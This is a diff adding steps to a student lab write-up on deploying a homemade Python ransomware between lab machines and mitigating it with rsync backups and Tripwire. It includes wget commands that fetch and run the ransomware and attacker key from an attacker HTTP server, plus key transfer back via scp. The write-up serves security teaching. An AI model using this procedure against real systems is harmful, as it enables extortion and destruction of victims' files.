@@ -33,3 +33,113 @@ The code used in key_decrypt.py can be found [here](https://github.com/Zacham17/
 The file_decrypt.py file decrypts the victims encrypted files. It uses the decrypted symmetric key to decrypt files with the ".getrekt" extension(which is the file extension given to the encrypted files). In order for this file to run, the decrypted symmetric key must be present. Once it runs, the files are decrypted.
 
 The code used in file_decrypt.py can be found [here](https://github.com/Zacham17/my-tech-journal/blob/master/SEC440/project4/file_decrypt.py)
+
+
+## Ransomware Execution and Decryption:
+The following steps outline the specific steps taken to execute the ransomware on the victim and go through the decryption process.
+
+### Encryption Process
+1. On both the attacker and victim systems run the commands:
+```
+sudo apt update
+sudo apt install python3-pip
+```
+
+2. On the Attacker device, create a directory by running the following commands:
+```
+mkdir ransom
+cd ransom
+```
+The zamsomware.py, key_decrypt.py, and file_decrypt.py files should be stored in the created directory.
+
+3. On the attacker, generate a public/private keypair using the following commands:
+```
+# To Generate the Private Key #
+openssl genpkey -algorithm RSA -out private_key.pem
+
+# To Generate the public key #
+openssl rsa -pubout -in private_key.pem -out public_key.pem
+```
+
+4. Start a simple python HTTP server on the attacker using the command: ```python3 -m http.server```
+
+5. On the Victim, create a directory called testFiles and move into it:
+```
+mkdir testFiles
+cd test
+```
+
+6. On the victim machine, from within the testFiles directory create files with the ".zam" file extension and add contents to each file. An example of commands to do this are below.
+```
+echo "I am a cool file" > file1.zam
+echo "I am the coolest file" > file2.zam
+echo "Hello there, I am a very special file" > pleaseDontEncrypt.zam
+```
+
+7. On the victim machine, download the ransomware and attacker's public key. This is done using wget:
+```
+wget http://10.0.5.6:8000/zamsomware.py
+wget http://10.0.5.6:8000/public_key.pem
+```
+
+8. Run the ransomware on the victim machine: ```python3 zamsomware.py```
+
+### Decryption Process:
+1. From the victim machine, transfer the encrypted symmetric key to the attacker. For simplicity, this is done with the scp command:
+```
+scp sym_key.enc champuser@10.0.5.6:/home/champuser/ransom/
+```
+
+2. On the attacker device, decrypt the symmetric key using the key_decrypt fie:
+```
+python3 key_decrypt.py
+```
+
+3. On the victim machine download the decrypted symmetric key and file_decrypt.py file from the attacker maching:
+```
+wget http://10.0.5.6:8000/sym_key.dec
+wget http://10.0.5.6:8000/file_decrypt.py
+
+```
+
+4. Use file_decrypt.py to decrypt the files on the victim device:
+```
+python3 file_decrypt.py
+```
+
+# Mitigation
+There are numerous methods that can be used to mitigate the effects of ransomware. The methods that I used in this project are directory backups and the usage of tripwire to detect directory changes.
+
+## Directory Backup
+Backups in linux can be created using either the rsync command or the tar command. 
+```
+# TAR Example #
+tar -zcf /var/backups/home.tgz
+
+# rsync Example #
+rsync -aAXv --delete --backup /sourceDIR /targetDIR
+```
+
+This project uses the rsync command. The command that I used to create a backup is below:
+```rsync -aAXv --delete --backup /home/zachary/testFiles/ /home/zachary/backups/testFiles_$(date +"%Y%m%d_%H%M%S")```
+
+
+## Tripwire
+Tripwire is used to monitor file integrity. It flags when files are modified or moved. This can be used to identify when the ransomware encrypts files.
+The following steps outline how to install Tripwire:
+1. Run the command ```sudo apt install -y tripwire```. Put the default inputs and enter passwords when prompted
+2. Run the command ```sudo tripwire --init```. This will cause errors due to directories not being found, but they are fixed in the next step.
+3. To determine which files are not found, run the command: ```sudo sh -c "tripwire --check | grep Filename > no-directory.txt"```. The paths shown in the created no-directory.txt file should be commented out in the /etc/tripwire/twpol.txt file.
+4. At the bottom of the /etc/tripwire/twppol.txt file, add the following contents:
+```
+# Ruleset for testFiles
+(
+  rulename = "Website Data Ruleset",
+  severity= $(SIG_HI)
+)
+{
+        /home/zachary/testFiles        -> $(SEC_CRIT);
+}
+```
+5. 
+## Using Cronjob to automate rsync and tripwire
